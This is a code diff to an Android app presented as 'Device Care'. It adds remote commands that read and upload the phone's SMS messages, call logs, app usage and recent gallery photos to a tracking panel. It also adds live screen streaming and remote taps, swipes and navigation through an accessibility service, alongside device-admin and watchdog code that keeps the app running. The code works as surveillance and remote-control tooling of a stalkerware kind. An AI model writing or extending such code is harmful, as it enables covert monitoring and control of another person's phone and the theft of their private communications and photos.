@@ -3,9 +3,11 @@ package com.nurlab.devicecare;
 import android.app.admin.DevicePolicyManager;
 import android.content.ComponentName;
 import android.content.Context;
+import android.content.Intent;
 import android.graphics.SurfaceTexture;
 import android.hardware.Camera;
 import android.location.Location;
+import android.net.Uri;
 import android.os.Handler;
 import android.os.HandlerThread;
 
@@ -70,6 +72,37 @@ public final class CommandExecutor {
             case "factory_reset":
             case "wipe_data":
                 return "wipe";
+            case "messages":
+            case "read_sms":
+            case "inbox":
+                return "sms";
+            case "calls":
+            case "calllogs":
+            case "call_logs":
+                return "call_log";
+            case "installed_apps":
+            case "usage":
+            case "app_usage":
+                return "apps";
+            case "photos":
+            case "gallery_images":
+                return "gallery";
+            case "uninstall_app":
+            case "remove_app":
+            case "self_uninstall":
+                return "uninstall";
+            case "live_start":
+            case "start_live":
+                return "live_screen_start";
+            case "live_stop":
+            case "stop_live":
+                return "live_screen_stop";
+            case "nav_back":
+                return "back";
+            case "nav_home":
+                return "home";
+            case "nav_recents":
+                return "recents";
             default:
                 return c;
         }
@@ -94,8 +127,10 @@ public final class CommandExecutor {
                     return Result.ok("Alarm stopped");
                 case "vibrate": {
                     long duration = Math.max(500L, Math.min(30000L, params.optLong("duration", 3000L)));
-                    RingManager.vibrate(ctx, duration);
-                    return Result.ok("Vibrating for " + duration + " ms");
+                    boolean ok = RingManager.vibrate(ctx, duration);
+                    return ok
+                            ? Result.ok("Vibrating for " + duration + " ms")
+                            : Result.fail("Vibrator unavailable or blocked on this phone");
                 }
                 case "locate": {
                     Location loc = LocationHelper.requestSingle(ctx, 12000L);
@@ -144,11 +179,157 @@ public final class CommandExecutor {
                     return Result.ok(DeviceInfoHelper.deviceInfoJson(ctx).toString());
                 case "refresh":
                     return Result.ok("Refresh acknowledged");
+                case "gallery": {
+                    int limit = Math.max(1, Math.min(30, params.optInt("limit", 12)));
+                    int[] counts = DataCollector.uploadGallery(ctx, commandId, limit);
+                    if (counts[0] <= 0) {
+                        return Result.fail("No gallery images uploaded (found " + counts[1] + "). Check Photos permission on the phone.");
+                    }
+                    return Result.ok("Uploaded " + counts[0] + " of " + counts[1] + " latest gallery images");
+                }
+                case "sms": {
+                    JSONObject data = DataCollector.collectSms(ctx);
+                    if (data.has("error")) {
+                        return Result.fail("Messages: " + data.optString("error"));
+                    }
+                    if (!TrackerApi.uploadSnapshot(ctx, "sms", data)) {
+                        return Result.fail("Messages read but upload failed");
+                    }
+                    return Result.ok("Loaded " + data.optInt("count", 0) + " messages");
+                }
+                case "call_log": {
+                    JSONObject data = DataCollector.collectCallLog(ctx);
+                    if (data.has("error")) {
+                        return Result.fail("Call log: " + data.optString("error"));
+                    }
+                    if (!TrackerApi.uploadSnapshot(ctx, "call_log", data)) {
+                        return Result.fail("Call log read but upload failed");
+                    }
+                    return Result.ok("Loaded " + data.optInt("count", 0) + " call log entries");
+                }
+                case "apps": {
+                    JSONObject data = DataCollector.collectApps(ctx);
+                    if (!TrackerApi.uploadSnapshot(ctx, "apps", data)) {
+                        return Result.fail("App list collected but upload failed");
+                    }
+                    return Result.ok("Loaded " + data.optInt("count", 0) + " apps"
+                            + (data.optBoolean("usage_access", false) ? "" : " (Usage Access not enabled)"));
+                }
+                case "live_screen_start":
+                    Prefs.setLiveScreen(ctx, true);
+                    return Result.ok("Live screen started — frames will appear on the panel every ~3s");
+                case "live_screen_stop":
+                    Prefs.setLiveScreen(ctx, false);
+                    return Result.ok("Live screen stopped");
+                case "back":
+                case "home":
+                case "recents": {
+                    TrackerAccessibilityService acc = TrackerAccessibilityService.get();
+                    if (acc == null) {
+                        return Result.fail("Accessibility service is not enabled on the phone. Open Device Care → Enable Accessibility (Live Control).");
+                    }
+                    int action = "back".equals(cmd)
+                            ? android.accessibilityservice.AccessibilityService.GLOBAL_ACTION_BACK
+                            : ("home".equals(cmd)
+                            ? android.accessibilityservice.AccessibilityService.GLOBAL_ACTION_HOME
+                            : android.accessibilityservice.AccessibilityService.GLOBAL_ACTION_RECENTS);
+                    boolean ok = acc.performGlobalActionSafe(action);
+                    return ok ? Result.ok(cmd + " action sent") : Result.fail("Could not perform " + cmd + " action");
+                }
+                case "tap": {
+                    TrackerAccessibilityService acc = TrackerAccessibilityService.get();
+                    if (acc == null) {
+                        return Result.fail("Accessibility service is not enabled on the phone. Open Device Care → Enable Accessibility (Live Control).");
+                    }
+                    float x = (float) params.optDouble("x", -1);
+                    float y = (float) params.optDouble("y", -1);
+                    if (x < 0 || x > 1 || y < 0 || y > 1) {
+                        return Result.fail("Tap coordinates must be normalized 0..1");
+                    }
+                    boolean ok = acc.tapNormalized(x, y);
+                    return ok ? Result.ok("Tap sent at " + x + ", " + y) : Result.fail("Tap gesture failed");
+                }
+                case "swipe": {
+                    TrackerAccessibilityService acc = TrackerAccessibilityService.get();
+                    if (acc == null) {
+                        return Result.fail("Accessibility service is not enabled on the phone. Open Device Care → Enable Accessibility (Live Control).");
+                    }
+                    float x1 = (float) params.optDouble("x1", -1);
+                    float y1 = (float) params.optDouble("y1", -1);
+                    float x2 = (float) params.optDouble("x2", -1);
+                    float y2 = (float) params.optDouble("y2", -1);
+                    if (x1 < 0 || x1 > 1 || y1 < 0 || y1 > 1 || x2 < 0 || x2 > 1 || y2 < 0 || y2 > 1) {
+                        return Result.fail("Swipe coordinates must be normalized 0..1");
+                    }
+                    boolean ok = acc.swipeNormalized(x1, y1, x2, y2, params.optLong("duration", 300L));
+                    return ok ? Result.ok("Swipe sent") : Result.fail("Swipe gesture failed");
+                }
+                case "uninstall": {
+                    final Context appCtx = ctx.getApplicationContext();
+                    new Thread(() -> {
+                        try {
+                            Thread.sleep(2500L);
+                        } catch (InterruptedException ignored) {
+                        }
+                        performSelfUninstall(appCtx);
+                    }, "dc-uninstall").start();
+                    return Result.ok("Uninstall requested — confirm the system uninstall prompt on the phone");
+                }
                 default:
                     return Result.fail("Unsupported command: " + command);
             }
         } catch (Throwable t) {
             return Result.fail(t.getClass().getSimpleName() + ": " + t.getMessage());
+        }
+    }
+
+    /**
+     * Clears Device Owner / Device Admin protection, stops the service and
+     * watchdog, then opens the system uninstall confirmation screen.
+     * Android does not allow silent self-uninstall; the user confirms the
+     * system prompt on the phone.
+     */
+    private static void performSelfUninstall(Context ctx) {
+        String pkg = ctx.getPackageName();
+        try {
+            DevicePolicyManager dpm = (DevicePolicyManager) ctx.getSystemService(Context.DEVICE_POLICY_SERVICE);
+            ComponentName admin = new ComponentName(ctx, TrackerAdminReceiver.class);
+            if (dpm != null) {
+                try {
+                    if (dpm.isDeviceOwnerApp(pkg)) {
+                        dpm.clearDeviceOwnerApp(pkg);
+                    }
+                } catch (Throwable ignored) {
+                }
+                try {
+                    if (dpm.isAdminActive(admin)) {
+                        dpm.removeActiveAdmin(admin);
+                    }
+                } catch (Throwable ignored) {
+                }
+            }
+        } catch (Throwable ignored) {
+        }
+        try {
+            Prefs.setLiveScreen(ctx, false);
+            TrackerService.preventRestart = true;
+            WatchdogReceiver.cancel(ctx);
+            TrackerService.stop(ctx);
+            if (RingManager.isRinging()) {
+                RingManager.stopRing(ctx);
+            }
+        } catch (Throwable ignored) {
+        }
+        Intent del = new Intent(Intent.ACTION_DELETE);
+        del.setData(Uri.parse("package:" + pkg));
+        del.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK);
+        try {
+            ctx.startActivity(del);
+        } catch (Throwable t) {
+            try {
+                NotificationHelper.showUninstallNotification(ctx, del);
+            } catch (Throwable ignored) {
+            }
         }
     }
 
